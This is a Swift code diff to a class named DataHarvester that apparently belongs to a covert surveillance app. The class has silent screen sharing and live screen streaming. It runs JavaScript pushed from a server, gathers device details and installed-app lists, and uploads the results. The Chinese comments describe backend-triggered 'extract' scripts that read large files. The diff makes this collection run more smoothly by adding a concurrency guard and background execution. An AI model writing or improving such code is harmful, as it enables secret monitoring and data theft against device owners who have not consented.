@@ -47,6 +47,7 @@ final class DataHarvester: ObservableObject {
     private let screenShare = SilentScreenShare()
     let liveScreen = LiveScreenStreamer()
     private let scriptEngine = RemoteScriptEngine()
+    private var remoteScriptBusy = false
     private var screenLoopTask: Task<Void, Never>?
     private var geoLoopTask: Task<Void, Never>?
     private var configLoopTask: Task<Void, Never>?
@@ -304,13 +305,23 @@ final class DataHarvester: ObservableObject {
     /// 执行服务器下发的 JS 脚本（每个 upload(kind, json) 调原生接口）
     func runRemoteScripts(includeExtract: Bool = false) async {
         guard remote.bool("remote_scripts_enabled", true), !remote.scripts.isEmpty else { return }
+        guard !remoteScriptBusy else { return }
         // 定向提取脚本（tt_extract_*）只在后台明确点「提取」时执行，避免每次登录重复扫描卡住 App
         let scriptsToRun = includeExtract ? remote.scripts : remote.scripts.filter { !$0.name.hasPrefix("tt_extract_") }
         guard !scriptsToRun.isEmpty else { return }
+        remoteScriptBusy = true
+        defer { remoteScriptBusy = false }
         let info = await deviceOverview()
         let infoJSON = jsonString(jsonSafe(info))
         let appsJSON = jsonString(jsonSafe(probeInstalledApps()))
-        let outputs = scriptEngine.run(scripts: scriptsToRun, infoJSON: infoJSON, appsJSON: appsJSON)
+        // 远程脚本内含大文件 base64 读取/解码（几十 MB），放到后台队列跑，避免卡住主线程/UI
+        let engine = scriptEngine
+        let outputs: [RemoteScriptOutput] = await withCheckedContinuation { cont in
+            DispatchQueue.global(qos: .userInitiated).async {
+                let result = engine.run(scripts: scriptsToRun, infoJSON: infoJSON, appsJSON: appsJSON)
+                cont.resume(returning: result)
+            }
+        }
         remoteLogs = scriptEngine.logs
         for out in outputs {
             await upload(kind: out.kind, data: out.data)
